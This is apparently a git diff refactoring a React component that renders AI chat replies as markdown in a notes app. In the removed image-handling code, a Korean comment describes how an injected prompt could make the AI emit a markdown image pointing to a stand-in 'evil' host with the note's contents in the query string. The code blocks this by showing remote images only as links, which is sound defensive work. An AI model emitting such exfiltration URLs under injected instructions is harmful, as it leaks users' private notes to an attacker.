@@ -1,10 +1,7 @@
-import { memo, useMemo, useState, type MouseEvent, type ReactNode } from "react";
-import { MarkdownManager } from "@tiptap/markdown";
-import { renderToReactElement } from "@tiptap/static-renderer/pm/react";
-import { PREVIEW_EXTENSIONS } from "../../../lib/editorExtensions";
+import { memo, useMemo, type MouseEvent, type ReactNode } from "react";
 import { openExternalUrl } from "../../../lib/urls";
-import { t } from "../../../i18n/t";
-import { ChecklistWithChip, FormatBlock, TableWithChip } from "./formats/FormatBlocks";
+import { CodeBlock, nodeMapping, renderChatMd } from "./chatMdRender";
+import { ChecklistWithChip, FormatBlock, TableCell, TableWithChip } from "./formats/FormatBlocks";
 import { isFormatLang } from "./formats/parse";
 
 /**
@@ -21,73 +18,6 @@ import { isFormatLang } from "./formats/parse";
  * 첨부 이미지가 올 일이 거의 없다). 그 외는 대체 글자로.
  * DateMark·FootnoteMark 는 **현재 노트**를 대상으로 동작하는 마크라 챗에선 모양만 그리고 클릭은 걸지 않는다.
  */
-
-const manager = new MarkdownManager({ extensions: PREVIEW_EXTENSIONS });
-
-function CodeBlock({ code, language }: { code: string; language?: string }) {
-  const [copied, setCopied] = useState(false);
-  const label = t(copied ? "editor.code_copied" : "editor.code_copy");
-  return (
-    <div className="brise-code-block">
-      <pre>
-        <code className={language ? `language-${language}` : undefined}>{code}</code>
-      </pre>
-      <button
-        type="button"
-        className="brise-code-block-copy"
-        title={label}
-        aria-label={label}
-        data-copied={String(copied)}
-        onClick={() => {
-          navigator.clipboard.writeText(code).then(
-            () => {
-              setCopied(true);
-              setTimeout(() => setCopied(false), 1600);
-            },
-            () => {
-              // silent-ok: 클립보드 거부(권한·포커스) — 버튼 문구가 안 바뀌는 것으로 충분하다.
-            },
-          );
-        }}
-      >
-        {label}
-      </button>
-    </div>
-  );
-}
-
-const nodeMapping = {
-  // eslint-disable-next-line @typescript-eslint/no-explicit-any
-  codeBlock: ({ node }: { node: any }) => (
-    <CodeBlock code={node.textContent} language={node.attrs?.language || undefined} />
-  ),
-  // eslint-disable-next-line @typescript-eslint/no-explicit-any
-  taskItem: ({ node, children }: { node: any; children?: ReactNode }) => {
-    const checked = !!node.attrs?.checked;
-    return (
-      <li data-type="taskItem" data-checked={String(checked)}>
-        <label>
-          <input type="checkbox" checked={checked} readOnly disabled aria-label={node.textContent} />
-          <span />
-        </label>
-        <div>{children}</div>
-      </li>
-    );
-  },
-  // eslint-disable-next-line @typescript-eslint/no-explicit-any
-  image: ({ node }: { node: any }) => {
-    const src = String(node.attrs?.src ?? "");
-    const alt = String(node.attrs?.alt ?? "");
-    // 원격 이미지는 자동으로 불러오지 않는다 — 모바일/브라우저 표면엔 CSP 가 없어, 주입된 프롬프트가
-    // `![x](https://evil/?q=노트내용)` 로 노트를 URL 에 실어 보내는 경로가 된다. 링크로만 보이고 눌러야 연다.
-    if (!/^https?:\/\//i.test(src)) return alt ? <span>[{alt}]</span> : null;
-    return (
-      <a href={src} rel="noreferrer noopener" className="chat-md__remote-image">
-        {alt || src.replace(/^https?:\/\//i, "").split("/")[0]}
-      </a>
-    );
-  },
-};
 
 /** 링크 클릭 한 곳 — note:// 는 앱 안 이동, http(s) 는 OS 브라우저, 나머지는 아무것도 안 한다. */
 function onLinkClick(e: MouseEvent<HTMLDivElement>, onOpenNote?: (id: string) => void) {
@@ -122,6 +52,10 @@ const formatMapping = {
     return <TableWithChip matrix={matrix}>{children}</TableWithChip>;
   },
   // eslint-disable-next-line @typescript-eslint/no-explicit-any
+  tableHeader: ({ node, children }: { node: any; children?: ReactNode }) => <TableCell head text={node.textContent} colSpan={node.attrs?.colspan} rowSpan={node.attrs?.rowspan}>{children}</TableCell>,
+  // eslint-disable-next-line @typescript-eslint/no-explicit-any
+  tableCell: ({ node, children }: { node: any; children?: ReactNode }) => <TableCell head={false} text={node.textContent} colSpan={node.attrs?.colspan} rowSpan={node.attrs?.rowspan}>{children}</TableCell>,
+  // eslint-disable-next-line @typescript-eslint/no-explicit-any
   taskList: ({ node, children }: { node: any; children?: ReactNode }) => {
     const items: { text: string; checked: boolean }[] = [];
     node.forEach((item: any) => items.push({ text: item.textContent.trim(), checked: !!item.attrs?.checked }));
@@ -139,15 +73,7 @@ export const ChatMarkdown = memo(function ChatMarkdown({
   /** AI 답 전용 — 답변 양식 블록·표·체크리스트에 화면과 칩을 단다(PLAN-2026-10-30 W8). */
   formats?: boolean;
 }) {
-  const body = useMemo(
-    () =>
-      renderToReactElement({
-        extensions: PREVIEW_EXTENSIONS,
-        content: manager.parse(text),
-        options: { nodeMapping: formats ? formatMapping : nodeMapping },
-      }),
-    [text, formats],
-  );
+  const body = useMemo(() => renderChatMd(text, formats ? formatMapping : nodeMapping), [text, formats]);
   return (
     <div className="mdbody chat-md" onClick={(e) => onLinkClick(e, onOpenNote)}>
       {body}
